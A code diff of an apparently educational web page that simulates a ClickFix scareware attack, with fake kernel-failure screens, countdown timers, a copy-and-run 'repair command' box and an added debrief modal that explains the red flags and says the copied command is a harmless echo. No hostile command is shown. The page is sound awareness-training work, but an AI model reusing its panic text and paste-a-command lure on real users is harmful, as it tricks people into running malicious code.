@@ -4,22 +4,18 @@
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
     <title>!! SYSTEM MELTDOWN IMMINENT !!</title>
-    <link
-      href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700&family=Roboto:wght@400;700&family=Roboto+Mono:wght@400;700&display=swap"
-      rel="stylesheet"
-    />
     <style>
       :root {
-        --bg-color: #0a0a0a; /* Darker background */
+        --bg-color: #0a0a0a;
         --text-color: #e0e0e0;
-        --accent-color: #ff0000; /* Intense Red */
-        --secondary-accent: #ff9900; /* Intense Orange/Yellow */
-        --info-color: #00ccff; /* Bright Blue */
-        --success-color: #00ff00; /* Bright Green */
-        --border-color: #550000; /* Dark Red Border */
-        --font-main: "Roboto", sans-serif;
-        --font-mono: "Roboto Mono", monospace;
-        --font-digital: "Orbitron", sans-serif; /* Digital-style font */
+        --accent-color: #ff1e1e;
+        --secondary-accent: #ff9900;
+        --info-color: #00ccff;
+        --success-color: #00e676;
+        --border-color: #550000;
+        --font-main: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+        --font-mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+        --font-digital: ui-monospace, "SF Mono", "Courier New", monospace;
       }
 
       * {
@@ -30,10 +26,9 @@
 
       html,
       body {
-        height: 100%;
+        min-height: 100dvh;
         width: 100%;
-        overflow: hidden;
-        cursor: none; /* Hide cursor to add to panic */
+        overflow-x: hidden;
       }
 
       body {
@@ -45,107 +40,116 @@
         display: flex;
         justify-content: center;
         align-items: center;
+        padding: 16px;
         font-size: 16px;
-        line-height: 1.6;
+        line-height: 1.55;
       }
 
       .container {
-        background-color: rgba(
-          10,
-          10,
-          10,
-          0.9
-        ); /* Slightly transparent dark bg */
+        background-color: rgba(10, 10, 10, 0.94);
         border: 2px solid var(--border-color);
-        border-radius: 0px; /* Sharp corners */
-        box-shadow: 0 0 40px rgba(255, 0, 0, 0.6),
-          inset 0 0 15px rgba(255, 0, 0, 0.4);
-        width: 95%;
-        max-width: 850px;
-        height: 95%;
-        max-height: 650px;
+        box-shadow: 0 0 40px rgba(255, 0, 0, 0.55), inset 0 0 15px rgba(255, 0, 0, 0.35);
+        width: 100%;
+        max-width: 860px;
+        min-height: 540px;
+        max-height: calc(100dvh - 32px);
         display: flex;
         flex-direction: column;
         overflow: hidden;
-        animation: borderPulse 1s infinite alternate;
+        animation: borderPulse 1.2s infinite alternate;
       }
 
       .title-bar {
         background-color: var(--accent-color);
-        padding: 8px 15px;
+        padding: 10px 16px;
         border-bottom: 2px solid #ff6666;
-        font-weight: bold;
+        font-weight: 700;
         text-align: center;
-        color: #000; /* Black text on red */
-        font-size: 1.2em;
-        text-shadow: 0 0 3px rgba(255, 255, 255, 0.5);
-        animation: flicker 0.1s infinite alternate;
+        color: #000;
+        font-size: clamp(0.95rem, 2.4vw, 1.2rem);
+        letter-spacing: 0.08em;
+        animation: flicker 0.15s infinite alternate;
         font-family: var(--font-digital);
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        gap: 10px;
+        flex-wrap: wrap;
+      }
+
+      .title-bar-text {
+        flex: 1;
+        text-align: center;
+      }
+
+      .debrief-chip {
+        background: #0a0a0a;
+        color: #ffcccc;
+        border: 1px solid #000;
+        padding: 4px 10px;
+        font-family: var(--font-main);
+        font-size: 0.78rem;
+        font-weight: 600;
+        cursor: pointer;
+        letter-spacing: 0.02em;
+      }
+
+      .debrief-chip:hover {
+        background: #1f0000;
+        color: #fff;
       }
 
       .content-area {
-        flex-grow: 1;
-        padding: 15px;
-        overflow-y: auto; /* Allow scrolling if content overflows */
+        flex: 1;
+        padding: 20px;
+        overflow-y: auto;
         display: flex;
         flex-direction: column;
-        justify-content: center; /* Center content vertically initially */
-        align-items: center; /* Center content horizontally */
-        position: relative; /* Needed for pseudo-elements */
+        justify-content: center;
+        align-items: center;
+        position: relative;
       }
 
-      /* Scanline Overlay */
       .content-area::after {
         content: "";
         position: absolute;
-        top: 0;
-        left: 0;
-        right: 0;
-        bottom: 0;
-        background: linear-gradient(
-            rgba(18, 16, 16, 0) 50%,
-            rgba(0, 0, 0, 0.25) 50%
-          ),
-          linear-gradient(
-            90deg,
-            rgba(255, 0, 0, 0.06),
-            rgba(0, 255, 0, 0.02),
-            rgba(0, 0, 255, 0.06)
-          );
+        inset: 0;
+        background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.25) 50%),
+          linear-gradient(90deg, rgba(255, 0, 0, 0.05), rgba(0, 255, 0, 0.02), rgba(0, 0, 255, 0.05));
         background-size: 100% 4px, 6px 100%;
         z-index: 2;
         pointer-events: none;
-        animation: scanlines 0.2s linear infinite;
+        animation: scanlines 0.25s linear infinite;
       }
 
-      /* --- Initial Failure Screen --- */
       #failure-screen {
         text-align: center;
         animation: fadeIn 0.5s ease-out, screenShake 0.3s 3;
         z-index: 1;
+        width: 100%;
       }
 
-      #failure-screen .icon {
-        font-size: 5em;
+      .hazard-icon {
+        width: 84px;
+        height: 84px;
+        margin: 0 auto 16px;
         color: var(--accent-color);
-        margin-bottom: 15px;
-        animation: pulse 0.8s infinite ease-in-out;
-        text-shadow: 0 0 20px var(--accent-color);
+        filter: drop-shadow(0 0 18px rgba(255, 30, 30, 0.8));
+        animation: pulse 0.85s infinite ease-in-out;
       }
 
       #failure-screen h2 {
         color: var(--accent-color);
         margin-bottom: 10px;
-        font-size: 2.2em;
+        font-size: clamp(1.4rem, 4vw, 2.2rem);
         font-family: var(--font-digital);
-        text-transform: uppercase;
         letter-spacing: 2px;
       }
 
       #failure-screen p {
-        font-size: 1.2em;
-        max-width: 600px;
-        margin: 0 auto 15px auto;
+        font-size: 1.05rem;
+        max-width: 580px;
+        margin: 0 auto 16px;
         color: var(--secondary-accent);
       }
 
@@ -154,28 +158,27 @@
       }
 
       #initial-countdown-label {
-        font-size: 1em;
+        font-size: 0.95rem;
         color: var(--text-color);
         display: block;
-        margin-bottom: 5px;
+        margin-bottom: 6px;
       }
 
       #initial-countdown {
         font-family: var(--font-digital);
-        font-size: 3.5em;
+        font-size: 3.4rem;
+        font-weight: 700;
         color: var(--accent-color);
-        text-shadow: 0 0 10px var(--accent-color);
+        text-shadow: 0 0 12px var(--accent-color);
         animation: pulse 0.5s infinite alternate;
       }
 
-      /* --- Diagnostic Scan Screen --- */
       #scan-screen {
         width: 100%;
-        height: 100%;
-        display: none; /* Hidden initially */
+        display: none;
         flex-direction: column;
-        justify-content: flex-start; /* Align content to top */
-        align-items: stretch; /* Stretch children */
+        justify-content: flex-start;
+        align-items: stretch;
         z-index: 1;
       }
 
@@ -183,123 +186,106 @@
         display: flex;
         justify-content: space-between;
         align-items: center;
+        gap: 10px;
+        flex-wrap: wrap;
         margin-bottom: 10px;
-        padding: 0 5px;
+        padding: 0 4px;
       }
 
       #scan-screen h3 {
         color: var(--info-color);
-        font-size: 1.5em;
+        font-size: clamp(1.05rem, 2.6vw, 1.4rem);
         font-family: var(--font-digital);
         text-shadow: 0 0 5px var(--info-color);
       }
 
       #scan-timer {
         font-family: var(--font-mono);
-        font-size: 1em;
+        font-size: 0.95rem;
         color: var(--secondary-accent);
       }
 
       .scan-log-container {
-        background-color: rgba(0, 0, 0, 0.7);
+        background-color: rgba(0, 0, 0, 0.75);
         border: 1px solid var(--border-color);
-        border-radius: 0px;
         padding: 10px;
         font-family: var(--font-mono);
-        font-size: 0.85em; /* Smaller font for more logs */
-        height: 280px; /* Increased height */
-        overflow-y: scroll;
-        margin-bottom: 10px;
+        font-size: 0.82rem;
+        height: 260px;
+        overflow-y: auto;
+        margin-bottom: 12px;
         white-space: pre-wrap;
-        line-height: 1.3; /* Tighter lines */
-        flex-shrink: 0;
+        word-break: break-word;
+        line-height: 1.35;
         scrollbar-width: thin;
         scrollbar-color: var(--accent-color) #111;
-      }
-      .scan-log-container::-webkit-scrollbar {
-        width: 8px;
-      }
-      .scan-log-container::-webkit-scrollbar-track {
-        background: #111;
-      }
-      .scan-log-container::-webkit-scrollbar-thumb {
-        background-color: var(--accent-color);
-        border-radius: 0;
-        border: 1px solid #330000;
       }
 
       .scan-log-container code {
         display: block;
-        margin-bottom: 2px;
+        margin-bottom: 3px;
       }
+
       .log-ok {
         color: var(--success-color);
       }
+
       .log-warn {
         color: var(--secondary-accent);
-        animation: flickerWarning 0.2s infinite alternate;
+        animation: flickerWarning 0.25s infinite alternate;
       }
+
       .log-error {
         color: var(--accent-color);
-        font-weight: bold;
+        font-weight: 700;
         background-color: rgba(100, 0, 0, 0.3);
-        animation: flickerError 0.1s infinite alternate;
+        animation: flickerError 0.15s infinite alternate;
       }
+
       .log-info {
         color: var(--info-color);
       }
+
       .log-critical {
         color: #fff;
         background-color: var(--accent-color);
-        font-weight: bold;
-        padding: 1px 3px;
+        font-weight: 700;
+        padding: 2px 4px;
         animation: pulse 0.5s infinite;
-        text-transform: uppercase;
       }
 
       .progress-container {
         width: 100%;
-        background-color: #444;
+        background-color: #333;
         border: 1px solid var(--border-color);
         overflow: hidden;
-        height: 25px; /* Taller bar */
-        margin-bottom: 5px;
-        flex-shrink: 0;
+        height: 26px;
+        margin-bottom: 8px;
         position: relative;
       }
-      /* Glitch effect on progress bar */
+
       .progress-container::before {
         content: "";
         position: absolute;
-        top: 0;
-        left: 0;
-        width: 100%;
-        height: 100%;
-        background: repeating-linear-gradient(
-          0deg,
-          rgba(255, 255, 255, 0.05),
-          rgba(255, 255, 255, 0.05) 1px,
-          transparent 1px,
-          transparent 4px
-        );
-        animation: glitchLines 0.1s infinite linear;
+        inset: 0;
+        background: repeating-linear-gradient(0deg, rgba(255, 255, 255, 0.05), rgba(255, 255, 255, 0.05) 1px, transparent 1px, transparent 4px);
+        animation: glitchLines 0.12s infinite linear;
         pointer-events: none;
-        z-index: 1; /* Above the bar */
+        z-index: 1;
       }
 
       .progress-bar {
         width: 0%;
         height: 100%;
         background: linear-gradient(to right, var(--info-color), #0088aa);
-        transition: width 0.1s linear; /* Faster transition */
+        transition: width 0.12s linear;
         text-align: center;
-        line-height: 25px;
-        font-size: 0.9em;
-        font-weight: bold;
+        line-height: 26px;
+        font-size: 0.88rem;
+        font-weight: 700;
         color: #000;
-        text-shadow: 0 0 2px rgba(255, 255, 255, 0.5);
-        position: relative; /* Needed for z-index */
-        z-index: 0; /* Below glitch */
+        position: relative;
+        z-index: 0;
       }
 
       .progress-bar.error {
@@ -310,18 +296,15 @@
       #scan-status {
         text-align: center;
         min-height: 1.6em;
-        font-size: 1.1em;
+        font-size: 1.02rem;
         color: var(--secondary-accent);
-        font-weight: bold;
-        text-transform: uppercase;
-        flex-shrink: 0;
+        font-weight: 700;
         animation: flickerWarningText 0.5s infinite alternate;
       }
 
-      /* --- Repair Screen --- */
       #repair-screen {
         width: 100%;
-        display: none; /* Hidden initially */
+        display: none;
         text-align: center;
         animation: fadeIn 0.5s ease-out;
         z-index: 1;
@@ -329,10 +312,12 @@
 
       .repair-header {
         display: flex;
-        justify-content: space-around; /* Space out elements */
+        justify-content: space-around;
         align-items: center;
-        margin-bottom: 15px;
-        padding: 10px;
+        gap: 16px;
+        flex-wrap: wrap;
+        margin-bottom: 14px;
+        padding: 12px;
         background-color: rgba(100, 0, 0, 0.3);
         border: 1px dashed var(--secondary-accent);
       }
@@ -340,96 +325,92 @@
       .countdown-container {
         text-align: center;
       }
+
       .countdown-label {
         display: block;
         color: var(--secondary-accent);
-        font-size: 0.9em;
-        margin-bottom: -5px; /* Overlap slightly */
-        text-transform: uppercase;
+        font-size: 0.85rem;
+        margin-bottom: 2px;
       }
+
       #repair-countdown {
         font-family: var(--font-digital);
-        font-size: 3.5em;
+        font-size: clamp(2.1rem, 6vw, 3.3rem);
+        font-weight: 700;
         color: var(--accent-color);
         line-height: 1;
         text-shadow: 0 0 10px var(--accent-color);
       }
+
       #repair-countdown.critical {
         animation: pulse 0.4s infinite;
       }
 
       .stability-container {
         text-align: center;
-        width: 150px;
+        width: 180px;
+        max-width: 100%;
       }
+
       .stability-label {
         display: block;
         color: var(--info-color);
-        font-size: 0.9em;
-        margin-bottom: 5px;
-        text-transform: uppercase;
+        font-size: 0.85rem;
+        margin-bottom: 6px;
       }
+
       .stability-progress {
         width: 100%;
-        height: 10px;
-        background-color: #444;
+        height: 12px;
+        background-color: #333;
         border: 1px solid var(--info-color);
-        position: relative;
       }
+
       #stability-bar {
-        width: 100%; /* Starts full */
+        width: 100%;
         height: 100%;
         background-color: var(--info-color);
         transition: width 1s linear, background-color 1s linear;
       }
+
       #stability-bar.low {
         background-color: var(--secondary-accent);
       }
+
       #stability-bar.critical {
         background-color: var(--accent-color);
       }
 
       #repair-screen h2 {
         color: var(--accent-color);
-        margin-bottom: 5px;
-        font-size: 1.8em;
+        margin-bottom: 6px;
+        font-size: clamp(1.15rem, 3.2vw, 1.7rem);
         font-family: var(--font-digital);
-        text-transform: uppercase;
         letter-spacing: 1px;
-        animation: flickerErrorText 0.2s infinite alternate;
+        animation: flickerErrorText 0.25s infinite alternate;
       }
 
       #repair-screen p.subtitle {
-        margin-bottom: 15px;
-        font-size: 1.1em;
+        margin-bottom: 14px;
+        font-size: 1rem;
         color: var(--secondary-accent);
       }
 
       .repair-instructions {
-        background-color: rgba(30, 0, 0, 0.5);
+        background-color: rgba(30, 0, 0, 0.55);
         border: 1px solid var(--accent-color);
-        border-radius: 0px;
-        padding: 15px;
+        padding: 16px;
         text-align: left;
-        margin-bottom: 15px;
-        font-size: 0.95em;
+        margin-bottom: 14px;
+        font-size: 0.94rem;
         position: relative;
       }
+
       .repair-instructions::before {
-        /* Warning Stripes */
         content: "";
         position: absolute;
-        top: 0;
-        left: 0;
-        right: 0;
-        bottom: 0;
-        background: repeating-linear-gradient(
-          -45deg,
-          rgba(255, 153, 0, 0.1),
-          rgba(255, 153, 0, 0.1) 10px,
-          rgba(255, 153, 0, 0) 10px,
-          rgba(255, 153, 0, 0) 20px
-        );
+        inset: 0;
+        background: repeating-linear-gradient(-45deg, rgba(255, 153, 0, 0.09), rgba(255, 153, 0, 0.09) 10px, rgba(255, 153, 0, 0) 10px, rgba(255, 153, 0, 0) 20px);
         pointer-events: none;
         z-index: 0;
       }
@@ -437,284 +418,346 @@
       .repair-instructions > * {
         position: relative;
         z-index: 1;
-      } /* Ensure content is above stripes */
+      }
 
       .repair-instructions h4 {
         color: var(--secondary-accent);
         margin-bottom: 10px;
-        font-size: 1.2em;
+        font-size: 1.1rem;
         text-align: center;
-        text-transform: uppercase;
         text-shadow: 0 0 5px var(--secondary-accent);
       }
 
       .repair-instructions ol {
-        margin-left: 25px;
-        margin-bottom: 15px;
+        margin-left: 22px;
+        margin-bottom: 14px;
       }
+
       .repair-instructions li {
         margin-bottom: 8px;
       }
+
       .repair-instructions code {
-        background-color: #333;
-        padding: 2px 5px;
+        background-color: #2c2c2c;
+        padding: 2px 6px;
         border: 1px solid #555;
         border-radius: 3px;
         font-family: var(--font-mono);
         color: var(--text-color);
-        font-weight: bold;
+        font-weight: 700;
       }
+
       .repair-instructions .key-icon {
-        display: inline-block;
-        background-color: #444;
+        display: inline-flex;
+        align-items: center;
+        gap: 4px;
+        background-color: #3a3a3a;
         border: 1px solid #666;
-        padding: 1px 5px;
+        padding: 1px 6px;
         border-radius: 3px;
-        font-size: 0.9em;
+        font-size: 0.88em;
         margin: 0 2px;
-        box-shadow: 1px 1px 1px rgba(0, 0, 0, 0.3);
-        vertical-align: baseline;
         color: #eee;
-      }
-      .repair-instructions .key-icon svg {
-        width: 14px;
-        height: 14px;
-        margin-bottom: -2px;
-        fill: #ccc;
       }
 
       .command-area {
-        margin-bottom: 15px;
+        margin-top: 12px;
       }
+
       .command-label {
         display: block;
-        margin-bottom: 5px;
-        font-weight: bold;
+        margin-bottom: 6px;
+        font-weight: 700;
         color: var(--info-color);
+        font-size: 0.9rem;
       }
+
       .command-input-container {
         display: flex;
-        align-items: center;
+        align-items: stretch;
+        gap: 8px;
         background-color: #000;
         border: 1px solid var(--info-color);
-        border-radius: 0px;
-        padding: 5px 10px;
+        padding: 6px 8px;
       }
+
       .command-input {
-        flex-grow: 1;
+        flex: 1;
+        min-width: 0;
         font-family: var(--font-mono);
-        font-size: 0.9em;
-        color: var(--success-color); /* Green text like console */
+        font-size: 0.85rem;
+        color: var(--success-color);
         background: transparent;
         border: none;
         outline: none;
-        white-space: pre;
-        overflow-x: auto;
       }
+
       .copy-button {
         background-color: var(--info-color);
         color: #000;
         border: 1px solid #000;
-        padding: 5px 12px;
-        border-radius: 0px;
+        padding: 8px 16px;
         cursor: pointer;
-        font-weight: bold;
-        font-size: 0.9em;
-        margin-left: 10px;
+        font-weight: 700;
+        font-size: 0.88rem;
+        white-space: nowrap;
         transition: background-color 0.2s ease, transform 0.1s ease;
-        text-transform: uppercase;
       }
+
       .copy-button:hover {
         background-color: #66ffff;
       }
+
       .copy-button:active {
-        transform: scale(0.95);
+        transform: scale(0.96);
       }
+
       .copy-button.copied {
         background-color: var(--success-color);
       }
 
       .warning-final {
-        color: var(--accent-color);
-        background-color: rgba(50, 0, 0, 0.5);
+        color: #ff9e9e;
+        background-color: rgba(50, 0, 0, 0.55);
         border: 1px dashed var(--accent-color);
-        padding: 10px;
-        font-weight: bold;
-        margin-top: 15px;
-        font-size: 1em;
-        animation: pulse 0.7s infinite alternate;
-      }
-      .warning-final strong {
-        color: #fff;
-        text-transform: uppercase;
+        padding: 12px;
+        font-weight: 600;
+        font-size: 0.93rem;
+        animation: pulse 0.9s infinite alternate;
       }
 
-      /* --- Animations --- */
+      .warning-final strong {
+        color: #fff;
+      }
+
+      .debrief-backdrop {
+        position: fixed;
+        inset: 0;
+        background: rgba(5, 8, 15, 0.82);
+        display: none;
+        align-items: center;
+        justify-content: center;
+        padding: 16px;
+        z-index: 9999;
+      }
+
+      .debrief-backdrop.open {
+        display: flex;
+      }
+
+      .debrief-modal {
+        width: 100%;
+        max-width: 540px;
+        background: #12151f;
+        color: #eef2ff;
+        border: 1px solid #2e374d;
+        border-radius: 12px;
+        padding: 24px;
+        box-shadow: 0 24px 60px rgba(0, 0, 0, 0.55);
+        font-family: var(--font-main);
+        text-align: left;
+      }
+
+      .debrief-badge {
+        display: inline-block;
+        background: rgba(0, 204, 255, 0.15);
+        color: #66e0ff;
+        border: 1px solid rgba(0, 204, 255, 0.35);
+        border-radius: 999px;
+        padding: 3px 10px;
+        font-size: 0.78rem;
+        font-weight: 700;
+        margin-bottom: 10px;
+      }
+
+      .debrief-modal h3 {
+        font-size: 1.25rem;
+        margin-bottom: 8px;
+        color: #fff;
+      }
+
+      .debrief-modal p {
+        font-size: 0.94rem;
+        color: #c5cfe0;
+        margin-bottom: 12px;
+      }
+
+      .debrief-modal ul {
+        margin: 0 0 18px 18px;
+        color: #dbe3f2;
+        font-size: 0.92rem;
+      }
+
+      .debrief-modal li {
+        margin-bottom: 8px;
+      }
+
+      .debrief-actions {
+        display: flex;
+        justify-content: flex-end;
+        gap: 10px;
+        flex-wrap: wrap;
+      }
+
+      .debrief-btn {
+        background: #2563eb;
+        color: #fff;
+        border: none;
+        border-radius: 8px;
+        padding: 9px 16px;
+        font-weight: 600;
+        font-size: 0.9rem;
+        cursor: pointer;
+      }
+
+      .debrief-btn:hover {
+        background: #1d4ed8;
+      }
+
+      .debrief-btn.secondary {
+        background: #23293a;
+        color: #d6deed;
+        border: 1px solid #39425a;
+      }
+
+      .debrief-btn.secondary:hover {
+        background: #2d354a;
+      }
+
       @keyframes fadeIn {
-        from {
-          opacity: 0;
-        }
-        to {
-          opacity: 1;
-        }
+        from { opacity: 0; }
+        to { opacity: 1; }
       }
+
       @keyframes pulse {
-        0%,
-        100% {
-          transform: scale(1);
-          opacity: 0.9;
-        }
-        50% {
-          transform: scale(1.05);
-          opacity: 1;
-        }
+        0%, 100% { transform: scale(1); opacity: 0.92; }
+        50% { transform: scale(1.04); opacity: 1; }
       }
+
       @keyframes borderPulse {
         from {
           border-color: var(--border-color);
-          box-shadow: 0 0 40px rgba(255, 0, 0, 0.6),
-            inset 0 0 15px rgba(255, 0, 0, 0.4);
+          box-shadow: 0 0 32px rgba(255, 0, 0, 0.5), inset 0 0 12px rgba(255, 0, 0, 0.35);
         }
         to {
           border-color: #ff4d4d;
-          box-shadow: 0 0 50px rgba(255, 0, 0, 0.8),
-            inset 0 0 20px rgba(255, 0, 0, 0.6);
+          box-shadow: 0 0 46px rgba(255, 0, 0, 0.75), inset 0 0 18px rgba(255, 0, 0, 0.5);
         }
       }
+
       @keyframes bgPulse {
-        0% {
-          background-position: 0% 50%;
-        }
-        50% {
-          background-position: 100% 50%;
-        }
-        100% {
-          background-position: 0% 50%;
-        }
+        0% { background-position: 0% 50%; }
+        50% { background-position: 100% 50%; }
+        100% { background-position: 0% 50%; }
       }
+
       @keyframes flicker {
-        0%,
-        100% {
-          opacity: 1;
-        }
-        50% {
-          opacity: 0.8;
-        }
+        0%, 100% { opacity: 1; }
+        50% { opacity: 0.85; }
       }
+
       @keyframes flickerWarning {
-        0%,
-        100% {
-          color: var(--secondary-accent);
-        }
-        50% {
-          color: #ffcc66;
-        }
+        0%, 100% { color: var(--secondary-accent); }
+        50% { color: #ffcc66; }
       }
+
       @keyframes flickerError {
-        0%,
-        100% {
-          color: var(--accent-color);
-          background-color: rgba(100, 0, 0, 0.3);
-        }
-        50% {
-          color: #ff4d4d;
-          background-color: rgba(150, 0, 0, 0.4);
-        }
+        0%, 100% { color: var(--accent-color); background-color: rgba(100, 0, 0, 0.3); }
+        50% { color: #ff5c5c; background-color: rgba(150, 0, 0, 0.4); }
       }
+
       @keyframes flickerWarningText {
-        0%,
-        100% {
-          color: var(--secondary-accent);
-          text-shadow: 0 0 3px var(--secondary-accent);
-        }
-        50% {
-          color: #ffcc66;
-          text-shadow: 0 0 5px #ffcc66;
-        }
+        0%, 100% { color: var(--secondary-accent); }
+        50% { color: #ffcc66; }
       }
+
       @keyframes flickerErrorText {
-        0%,
-        100% {
-          color: var(--accent-color);
-          text-shadow: 0 0 3px var(--accent-color);
-        }
-        50% {
-          color: #ff4d4d;
-          text-shadow: 0 0 5px #ff4d4d;
-        }
+        0%, 100% { color: var(--accent-color); }
+        50% { color: #ff5c5c; }
       }
+
       @keyframes screenShake {
-        0%,
-        100% {
-          transform: translateX(0);
-        }
-        25% {
-          transform: translate(-3px, 2px) rotate(-0.5deg);
-        }
-        50% {
-          transform: translate(2px, -1px) rotate(0.5deg);
-        }
-        75% {
-          transform: translate(-1px, 3px) rotate(-0.2deg);
-        }
+        0%, 100% { transform: translateX(0); }
+        25% { transform: translate(-3px, 2px) rotate(-0.5deg); }
+        50% { transform: translate(2px, -1px) rotate(0.5deg); }
+        75% { transform: translate(-1px, 3px) rotate(-0.2deg); }
       }
+
       @keyframes progressBarErrorPulse {
-        from {
-          filter: brightness(1);
-        }
-        to {
-          filter: brightness(1.5);
-        }
+        from { filter: brightness(1); }
+        to { filter: brightness(1.4); }
       }
+
       @keyframes scanlines {
-        0% {
-          background-position: 0 0;
+        0% { background-position: 0 0; }
+        100% { background-position: 0 100%; }
+      }
+
+      @keyframes glitchLines {
+        0% { transform: translateY(0); }
+        10% { transform: translateY(-2px); }
+        20% { transform: translateY(1px); }
+        30%, 100% { transform: translateY(0); }
+      }
+
+      @media (max-width: 600px) {
+        body {
+          padding: 10px;
+          align-items: flex-start;
         }
-        100% {
-          background-position: 0 100%;
+        .container {
+          max-height: none;
+          min-height: calc(100dvh - 20px);
+        }
+        .content-area {
+          padding: 14px;
+        }
+        .command-input-container {
+          flex-direction: column;
+        }
+        .copy-button {
+          width: 100%;
+        }
+        .scan-log-container {
+          height: 210px;
         }
       }
-      @keyframes glitchLines {
-        0% {
-          transform: translateY(0);
-        }
-        10% {
-          transform: translateY(-2px);
-        }
-        20% {
-          transform: translateY(1px);
-        }
-        30% {
-          transform: translateY(0);
-        }
-        100% {
-          transform: translateY(0);
+
+      @media (prefers-reduced-motion: reduce) {
+        *,
+        *::before,
+        *::after {
+          animation: none !important;
+          transition: none !important;
         }
       }
     </style>
   </head>
   <body>
     <div class="container" id="main-container">
-      <div class="title-bar">!! SYSTEM KERNEL INTEGRITY FAILURE !!</div>
-      <div class="content-area">
-        <!-- 1. Initial Failure Screen -->
+      <div class="title-bar">
+        <span class="title-bar-text">!! SYSTEM KERNEL INTEGRITY FAILURE !!</span>
+        <button type="button" class="debrief-chip" id="openDebriefTop">Red Flags</button>
+      </div>
+      <div class="content-area" id="content-area">
         <div id="failure-screen">
-          <div class="icon">☣️</div>
-          <!-- Biohazard -->
+          <svg class="hazard-icon" viewBox="0 0 64 64" fill="none" aria-hidden="true">
+            <path d="M32 6L59 54H5L32 6Z" stroke="currentColor" stroke-width="4" stroke-linejoin="round" fill="rgba(255,30,30,0.14)" />
+            <circle cx="32" cy="34" r="4" fill="currentColor" />
+            <path d="M32 20V28M23 41L28 36M41 41L36 36" stroke="currentColor" stroke-width="3.5" stroke-linecap="round" />
+            <circle cx="32" cy="46" r="2.5" fill="currentColor" />
+          </svg>
           <h2>SYSTEM MELTDOWN IMMINENT</h2>
           <p>
             Catastrophic error cascade detected! Core OS functions unresponsive.
             Data corruption in progress. Immediate diagnostic required!
           </p>
           <div id="initial-countdown-container">
-            <span id="initial-countdown-label">
-              Forcing Diagnostic Scan In:
-            </span>
+            <span id="initial-countdown-label">Forcing Diagnostic Scan In:</span>
             <div id="initial-countdown">5</div>
           </div>
         </div>
 
-        <!-- 2. Diagnostic Scan Screen -->
         <div id="scan-screen">
           <div class="scan-header">
             <h3>SYSTEM INTEGRITY DIAGNOSTICS</h3>
@@ -727,7 +770,6 @@
           <div id="scan-status">INITIALIZING SCAN PROTOCOLS...</div>
         </div>
 
-        <!-- 3. Repair Screen -->
         <div id="repair-screen">
           <div class="repair-header">
             <div class="countdown-container">
@@ -744,40 +786,51 @@
 
           <h2>!! MULTIPLE CRITICAL FAILURES DETECTED !!</h2>
           <p class="subtitle">
-            Manual Override Required IMMEDIATELY to Prevent Total System
-            Collapse!
+            Manual Override Required IMMEDIATELY to Prevent Total System Collapse!
           </p>
 
           <div class="repair-instructions">
             <h4>EMERGENCY REPAIR PROTOCOL</h4>
-            <ol id="os-instructions">
-              <!-- Instructions will be added by JS -->
-            </ol>
+            <ol id="os-instructions"></ol>
             <div class="command-area">
               <label class="command-label" for="repairCommand">
-                CRITICAL REPAIR COMMAND (COPY & EXECUTE NOW!):
+                CRITICAL REPAIR COMMAND (COPY &amp; EXECUTE NOW!):
               </label>
               <div class="command-input-container">
-                <input
-                  type="text"
-                  class="command-input"
-                  id="repairCommand"
-                  readonly
-                />
-                <button class="copy-button" id="copyButton">COPY</button>
+                <input type="text" class="command-input" id="repairCommand" readonly />
+                <button type="button" class="copy-button" id="copyButton">COPY</button>
               </div>
             </div>
           </div>
           <div class="warning-final">
             <strong>WARNING:</strong>
             Failure to execute the repair command before the timer expires WILL
-            result in
-            <strong>PERMANENT DATA LOSS</strong>
-            and
-            <strong>IRREVERSIBLE SYSTEM DAMAGE</strong>
-            . Closing this window will accelerate the failure process!
-            <strong>DO NOT DELAY!</strong>
+            result in <strong>PERMANENT DATA LOSS</strong> and
+            <strong>IRREVERSIBLE SYSTEM DAMAGE</strong>. Closing this window
+            will accelerate the failure process! <strong>DO NOT DELAY!</strong>
           </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="debrief-backdrop" id="debriefBackdrop" role="dialog" aria-modal="true" aria-labelledby="debriefTitle">
+      <div class="debrief-modal">
+        <span class="debrief-badge">Tetapux Security Debrief</span>
+        <h3 id="debriefTitle">This is a simulated ClickFix scareware attack</h3>
+        <p>
+          Your computer is completely fine. Real scam pages combine fake kernel crash logs,
+          countdown timers, and clipboard copy buttons to trick you into running malicious commands yourself.
+          The command copied in this demo is a harmless <code>echo</code> string.
+        </p>
+        <ul>
+          <li><strong>Websites cannot scan your OS:</strong> A browser tab has no access to your kernel, memory sectors, MFT, or system drivers like <code>tcpip.sys</code>.</li>
+          <li><strong>Manufactured panic:</strong> Shaking screens, red logs, and 5-minute countdowns exist to rush you past your normal skepticism.</li>
+          <li><strong>ClickFix red flag:</strong> No legitimate website or OS repair tool will ever tell you to open Win+R or Terminal and paste a command from a webpage.</li>
+          <li><strong>Safe action:</strong> Simply close the tab. Never approve UAC or enter your sudo password for a browser prompt.</li>
+        </ul>
+        <div class="debrief-actions">
+          <button type="button" class="debrief-btn secondary" id="replayDemoBtn">Replay Demo</button>
+          <button type="button" class="debrief-btn" id="closeDebriefBtn">Got it</button>
         </div>
       </div>
     </div>
@@ -786,198 +839,118 @@
       const failureScreen = document.getElementById("failure-screen");
       const scanScreen = document.getElementById("scan-screen");
       const repairScreen = document.getElementById("repair-screen");
-      const mainContainer = document.getElementById("main-container"); // For shakes
+      const mainContainer = document.getElementById("main-container");
+      const contentArea = document.getElementById("content-area");
 
-      // Initial Countdown
-      const initialCountdownDisplay =
-        document.getElementById("initial-countdown");
-      let initialCountdownValue = 5;
-
-      // Scan Elements
+      const initialCountdownDisplay = document.getElementById("initial-countdown");
       const scanLog = document.getElementById("scan-log");
       const progressBar = document.getElementById("progress-bar");
       const scanStatus = document.getElementById("scan-status");
       const scanTimerDisplay = document.getElementById("scan-timer");
-      let scanSecondsElapsed = 0;
-      let scanTimerInterval;
 
-      // Repair Elements
-      const repairCountdownDisplay =
-        document.getElementById("repair-countdown");
+      const repairCountdownDisplay = document.getElementById("repair-countdown");
       const stabilityBar = document.getElementById("stability-bar");
       const repairCommandInput = document.getElementById("repairCommand");
       const copyButton = document.getElementById("copyButton");
       const osInstructions = document.getElementById("os-instructions");
-      let repairSecondsRemaining = 300; // 5 minutes
